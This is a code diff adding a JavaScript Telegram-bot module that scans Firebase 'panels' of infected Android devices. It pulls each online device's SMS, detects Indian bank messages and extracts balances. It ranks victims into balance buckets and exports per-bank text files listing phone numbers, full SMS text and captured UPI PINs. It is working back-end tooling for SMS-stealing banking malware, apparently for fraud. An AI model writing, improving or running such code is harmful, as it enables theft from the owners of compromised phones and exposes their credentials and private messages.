@@ -1,0 +1,312 @@
+import { Markup } from 'telegraf';
+import { fetchPanelDevices, normalizeFirebaseUrl } from './panelCore.mjs';
+import { mapPool } from './pool.mjs';
+import {
+  processBankMessages,
+  formatSmsWhen,
+  maxMoneyInText,
+} from './bankSms.mjs';
+
+const PANEL_PARALLEL = 72;
+const DEVICE_BATCH = 12;
+const SMS_LIMIT = 2000;
+const DAYS = 30;
+
+const BANK_RULES = [
+  { label: 'PNB', re: /PNB|PNBSMS|PNBANK|PUNJAB\s*NATIONAL/i },
+  { label: 'Bank of Baroda', re: /BARODA|BARBNK|BOB-|\bBOB\b|BANK\s*OF\s*BARODA/i },
+  { label: 'SBI', re: /SBI|SBIPSG|SBICRD|ONLINESBI|STATE\s*BANK/i },
+  { label: 'HDFC', re: /HDFC|HDFCBK|HDFCBN/i },
+  { label: 'ICICI', re: /ICICI|ICICIB|ICICIT/i },
+  { label: 'Axis Bank', re: /AXIS|UTIBBK|AXISBK/i },
+  { label: 'Kotak', re: /KOTAK|KMBL|KOTAKB/i },
+  { label: 'Canara Bank', re: /CANARA|CANBNK|CANBK/i },
+  { label: 'Bank of India', re: /BANK\s*OF\s*INDIA|\bBOI\b|BOIIND/i },
+  { label: 'Union Bank', re: /UNION\s*BANK|UNIONB|UBINBK/i },
+  { label: 'Yes Bank', re: /YES\s*BANK|YESBNK|YESB/i },
+  { label: 'IDFC First Bank', re: /IDFC|IDFCFB|IDFCBK/i },
+  { label: 'Federal Bank', re: /FEDERAL|FEDBNK|FEDBANK/i },
+  { label: 'RBL Bank', re: /RBL|RBLBNK|RBLBKL/i },
+  { label: 'Indian Bank', re: /INDIAN\s*BANK|INDBNK|INDIANB/i },
+  { label: 'IOB', re: /IOB|IOBBNK|IOBBK|INDIAN\s*OVERSEAS/i },
+  { label: 'UCO Bank', re: /UCO|UCOBNK|UCOBK/i },
+  { label: 'Central Bank', re: /CENTRAL\s*BANK|CENTBK|CENBNK/i },
+  { label: 'IndusInd Bank', re: /INDUSIND|INDB/i },
+  { label: 'AU Bank', re: /AU\s*BANK|AUBANK/i },
+  { label: 'Bandhan Bank', re: /BANDHAN|BANDHN/i },
+  { label: 'Karnataka Bank', re: /KARNATAKA\s*BANK|KARBK/i },
+  { label: 'Karur Vysya', re: /KARUR|KVBL|KVB\b/i },
+  { label: 'IDBI Bank', re: /IDBI|IDBIBK/i },
+  { label: 'India Post Bank', re: /IPPB|IPBMSG|POST\s*OFFICE/i },
+  { label: 'Airtel Payments', re: /AIRTEL\s*PAY|AIRPAY|AIRBNK/i },
+  { label: 'Paytm Payments', re: /PAYTM|PYTM/i },
+  { label: 'PhonePe', re: /PHONEPE|PHONPE/i },
+];
+
+export function detectBankLabel(sender, text) {
+  const blob = `${sender || ''} ${text || ''}`;
+  for (const { label, re } of BANK_RULES) {
+    if (re.test(blob)) return label;
+  }
+  const s = String(sender || '')
+    .replace(/^[^-]+-/, '')
+    .replace(/-.*$/, '')
+    .trim();
+  if (s.length >= 4 && /^[A-Z0-9]+$/i.test(s) && !/^\d+$/.test(s)) {
+    return s.toUpperCase();
+  }
+  return '';
+}
+
+async function fetchDeviceMessages(device, limit = SMS_LIMIT) {
+  const base = normalizeFirebaseUrl(device.panelUrl);
+  const path = `${base}/messages/${encodeURIComponent(device.id)}.json`;
+  const authKey = device.panelKey?.trim();
+  const timeoutMs = 9000;
+
+  const getJson = async url => {
+    const ctrl = new AbortController();
+    const timer = setTimeout(() => ctrl.abort(), timeoutMs);
+    try {
+      const res = await fetch(url, {
+        signal: ctrl.signal,
+        headers: { Accept: 'application/json' },
+      });
+      clearTimeout(timer);
+      if (!res.ok) return null;
+      const data = await res.json();
+      if (data?.error) return null;
+      return data;
+    } catch {
+      clearTimeout(timer);
+      return null;
+    }
+  };
+
+  const params = new URLSearchParams({ orderBy: '"$key"', limitToLast: String(limit) });
+  if (authKey) params.set('auth', authKey);
+  let data = await getJson(`${path}?${params}`);
+  if (!data) {
+    const qs = authKey ? `?${new URLSearchParams({ auth: authKey })}` : '';
+    data = await getJson(`${path}${qs}`);
+  }
+  return data;
+}
+
+function balanceFromSms(m) {
+  let bal = Math.max(m.avlAmount || 0, m.txnAmount || 0);
+  if (/avl\s*bal|available\s+bal/i.test(m.text)) {
+    bal = Math.max(bal, maxMoneyInText(m.text));
+  }
+  return bal;
+}
+
+function pickConnection(device) {
+  return async () => {
+    const data = await fetchDeviceMessages(device);
+    const { bankSms } = processBankMessages(data, DAYS);
+    let best = null;
+    for (const m of bankSms) {
+      const bank = detectBankLabel(m.sender, m.text);
+      if (!bank) continue;
+      const balance = balanceFromSms(m);
+      if (balance <= 0 && !/avl\s*bal/i.test(m.text)) continue;
+      if (!best || balance > best.balance) {
+        best = {
+          deviceId: device.id,
+          panelUrl: normalizeFirebaseUrl(device.panelUrl),
+          panelName: device.panelName || '',
+          phone: device.phone || '—',
+          status: device.status ? 'Online' : 'Offline',
+          bank,
+          balance,
+          sender: m.sender || '—',
+          time: formatSmsWhen(m.ts, m.time),
+          smsText: m.text,
+          hasPin: device.hasPin,
+          pinValue: device.pinValue || '',
+        };
+      }
+    }
+    return best;
+  };
+}
+
+function bucketBalance(bal) {
+  if (bal < 5000) return 'under5k';
+  if (bal < 10000) return '5k-10k';
+  if (bal < 20000) return '10k-20k';
+  if (bal < 50000) return '20k-50k';
+  if (bal < 100000) return '50k-100k';
+  return '100k+';
+}
+
+const BUCKET_LABELS = {
+  '5k-10k': '5k – 10k',
+  '10k-20k': '10k – 20k',
+  '20k-50k': '20k – 50k',
+  '50k-100k': '50k – 100k',
+  '100k+': '100k+',
+  under5k: 'Under 5k',
+};
+
+export async function runBankConnectionsScan(panels, onProgress) {
+  const t0 = Date.now();
+  const connections = [];
+  let onlineTotal = 0;
+  let panelsDone = 0;
+  const panelsWithBank = new Set();
+
+  await mapPool(panels, PANEL_PARALLEL, async panel => {
+    let devices = [];
+    try {
+      devices = await fetchPanelDevices(panel);
+    } catch {
+      devices = [];
+    }
+    const online = devices.filter(d => d.status);
+    onlineTotal += online.length;
+
+    for (let i = 0; i < online.length; i += DEVICE_BATCH) {
+      const chunk = online.slice(i, i + DEVICE_BATCH);
+      const rows = await Promise.all(chunk.map(d => pickConnection(d)()));
+      for (const r of rows) {
+        if (!r) continue;
+        connections.push(r);
+        panelsWithBank.add(panel.url.toLowerCase());
+      }
+    }
+
+    panelsDone++;
+    if (panelsDone % 30 === 0 || panelsDone === panels.length) {
+      onProgress?.({
+        panelsDone,
+        panelsTotal: panels.length,
+        onlineTotal,
+        connections: connections.length,
+      });
+    }
+  });
+
+  const byBank = new Map();
+  const buckets = {
+    '5k-10k': 0,
+    '10k-20k': 0,
+    '20k-50k': 0,
+    '50k-100k': 0,
+    '100k+': 0,
+    under5k: 0,
+  };
+  let over5k = 0;
+  for (const c of connections) {
+    byBank.set(c.bank, (byBank.get(c.bank) || 0) + 1);
+    const b = bucketBalance(c.balance);
+    buckets[b]++;
+    if (c.balance >= 5000) over5k++;
+  }
+
+  const banks = [...byBank.entries()].sort((a, b) => b[1] - a[1]);
+  const bankNames = banks.map(([name]) => name);
+
+  return {
+    connections,
+    banks: bankNames,
+    byBank,
+    stats: {
+      onlineTotal,
+      panelsTotal: panels.length,
+      panelsWithBank: panelsWithBank.size,
+      connectionCount: connections.length,
+      over5k,
+      buckets,
+      bankKindCount: banks.length,
+      elapsed: (Date.now() - t0) / 1000,
+    },
+  };
+}
+
+export function buildConnectionsSummary(scan, sourceLabel = 'Panel list') {
+  const s = scan.stats;
+  const lines = [
+    '━━━━━━━━━━━━━━━━━━━━',
+ '🏦 BANK CONNECTIONS SCAN',
+    '━━━━━━━━━━━━━━━━━━━━',
+    '',
+    `🟢 TOTAL ONLINE DEVICES: ${s.onlineTotal.toLocaleString('en-IN')}`,
+    `📄 Source: ${sourceLabel}`,
+    '',
+    `🌐 Total FBs: ${s.panelsTotal} | Live Bank FBs: ${s.panelsWithBank}`,
+    `🔗 Bank Connections: ${s.connectionCount} | 5k+: ${s.over5k}`,
+    '',
+    '💰 Balance ranges',
+  ];
+  for (const key of ['5k-10k', '10k-20k', '20k-50k', '50k-100k', '100k+', 'under5k']) {
+    lines.push(`  ${BUCKET_LABELS[key]}: ${s.buckets[key]}`);
+  }
+  lines.push('');
+  lines.push(`🏛 Banks (${s.bankKindCount}):`);
+  const sorted = [...scan.byBank.entries()].sort((a, b) => b[1] - a[1]);
+  for (const [name, count] of sorted.slice(0, 12)) {
+    lines.push(`  ${name}: ${count}`);
+  }
+  if (sorted.length > 12) lines.push(`  … +${sorted.length - 12} more (buttons niche)`);
+  lines.push('');
+  lines.push(`⏱ ${s.elapsed.toFixed(0)}s`);
+  lines.push('👇 Bank tap karo — us bank ki .txt file milegi');
+  return lines.join('\n');
+}
+
+export function buildConnectionsKeyboard(bankNames, byBank) {
+  const rows = [];
+  const pair = [];
+  bankNames.forEach((name, i) => {
+    const n = byBank?.get(name) ?? 0;
+    let label = `${name} (${n})`;
+    if (label.length > 28) label = `${name.slice(0, 14)}… (${n})`;
+    pair.push(Markup.button.callback(label, `bc|i|${i}`));
+    if (pair.length === 2) {
+      rows.push([...pair]);
+      pair.length = 0;
+    }
+  });
+  if (pair.length) rows.push(pair);
+  rows.push([Markup.button.callback('📦 All (sare bank)', 'bc|all')]);
+  return Markup.inlineKeyboard(rows);
+}
+
+function fmtInr(n) {
+  if (!n || !Number.isFinite(n)) return '—';
+  return `₹${n.toLocaleString('en-IN', { maximumFractionDigits: 2 })}`;
+}
+
+export function buildConnectionsTxt(records, title) {
+  const gen = new Date().toLocaleString('en-IN', { hour12: true, timeZone: 'Asia/Kolkata' });
+  const lines = [
+    `${title}`,
+    `Generated: ${gen}`,
+    `Records: ${records.length}`,
+    '',
+  ];
+  records.forEach((c, idx) => {
+    lines.push('─────────────────────');
+    if (records.length > 1) lines.push(`#${idx + 1}`);
+    lines.push(`Device: ${c.deviceId}`);
+    lines.push(`Status: ${c.status}`);
+    lines.push(`Balance: ${fmtInr(c.balance)}`);
+    lines.push(`Bank: ${c.bank}`);
+    lines.push(`Sender: ${c.sender}`);
+    lines.push(`Time: ${c.time}`);
+    lines.push(`FB: ${c.panelUrl}`);
+    if (c.phone && c.phone !== '—') lines.push(`Phone: ${c.phone}`);
+    if (c.hasPin && c.pinValue) lines.push(`UPI PIN: ${c.pinValue}`);
+    else if (c.hasPin) lines.push('UPI PIN: YES');
+    lines.push('');
+    lines.push(c.smsText);
+    lines.push('');
+  });
+  return lines.join('\n');
+}
+
+export function filterConnectionsByBank(connections, bankName) {
+  return connections.filter(c => c.bank === bankName);
+}
